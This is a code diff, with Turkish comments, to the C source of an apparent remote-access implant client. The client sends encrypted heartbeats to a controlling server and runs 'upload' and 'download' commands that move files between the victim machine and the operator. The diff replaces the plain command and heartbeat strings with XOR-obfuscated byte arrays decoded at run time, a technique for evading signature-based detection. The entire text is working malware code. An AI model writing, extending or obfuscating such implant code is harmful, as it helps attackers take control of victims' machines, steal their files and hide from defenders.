@@ -35,8 +35,10 @@ static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
 
 static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
 {
-    /* "HEARTBEAT" metnini AES ile şifrele ve gönder */
-    const char *hb_msg = "HEARTBEAT";
+   
+    /* "HEARTBEAT" kelimesinin 0xAA ile XOR'lanmış hali */
+    char hb_msg[] = { 0xe2, 0xef, 0xeb, 0xf8, 0xfe, 0xe8, 0xef, 0xeb, 0xfe, 0xaa };
+    crypto_xor_string(hb_msg, sizeof(hb_msg), 0xAA);
     uint8_t enc_hb[128];
     size_t enc_len;
 
@@ -163,14 +165,18 @@ int start_client(const char *host, uint16_t port)
                 break;
             }
             /* Upload command */
-            if (strncmp(cmd_buffer, "upload ", 7) == 0) {
+            char cmd_up[] = { 0xdf, 0xda, 0xc6, 0xc5, 0xcb, 0xce, 0x8a, 0xaa };
+            crypto_xor_string(cmd_up, sizeof(cmd_up), 0xAA);
+             if (strncmp(cmd_buffer, cmd_up, 7) == 0) {
                 char *filename = cmd_buffer + 7;
                 net_recv_file(conn.socket_fd, filename);
                 snprintf(out_buffer, sizeof(out_buffer), "Upload completed: %s", filename);
                 goto SEND_RESPONSE;
             }
             /* Download command */
-            else if (strncmp(cmd_buffer, "download ", 9) == 0) {
+            char cmd_down[] = { 0xce, 0xc5, 0xdd, 0xc4, 0xc6, 0xc5, 0xcb, 0xce, 0x8a, 0xaa };
+            crypto_xor_string(cmd_down, sizeof(cmd_down), 0xAA);
+            if (strncmp(cmd_buffer, cmd_down, 9) == 0) {
                 char *filename = cmd_buffer + 9;
                 net_send_file(conn.socket_fd, filename);
                 snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
